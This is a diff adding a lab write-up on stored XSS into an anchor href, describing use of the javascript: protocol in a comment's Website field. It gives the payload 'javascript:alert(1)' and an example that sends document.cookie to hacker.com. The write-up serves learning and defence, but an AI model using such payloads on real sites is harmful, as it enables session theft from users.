@@ -182,3 +182,31 @@ Explanation:
 
 Result:
 The payload executed successfully, displaying the alert box and solving the lab.
+
+## 🧪 Lab 8: Stored XSS into anchor href attribute with double quotes HTML-encoded
+
+**Concept:** 
+The application stores user input (e.g., in the comment section) and reflects it inside the `href` attribute of an anchor (`<a>`) tag. While double quotes are HTML-encoded (preventing attribute breakout), the `href` attribute allows the `javascript:` pseudo-protocol. This means we can inject JavaScript directly into the link.
+
+**Methodology:**
+1.  Navigated to the comment section and submitted a test comment.
+2.  Noticed the "Website" input field is reflected as a link (`<a href="...">`) next to the commenter's name.
+3.  Attempted to break out using `"><script>`, but double quotes were HTML-encoded.
+4.  Used the `javascript:` protocol in the Website field.
+
+**Payload Used (in the Website field):**
+```text
+javascript:alert(1)
+
+Result:
+
+· The payload was stored in the database.
+· When the comment was viewed, clicking the user's name executed the JavaScript payload, solving the lab.
+
+Real-World Impact:
+
+· Attackers can use javascript:fetch('https://hacker.com?c='+document.cookie) to steal session cookies. Because this is Stored XSS, any user who clicks the infected link will be compromised.
+
+Key Takeaway:
+
+· Always validate and sanitize URL inputs. Don't allow dangerous protocols like javascript: in href attributes.
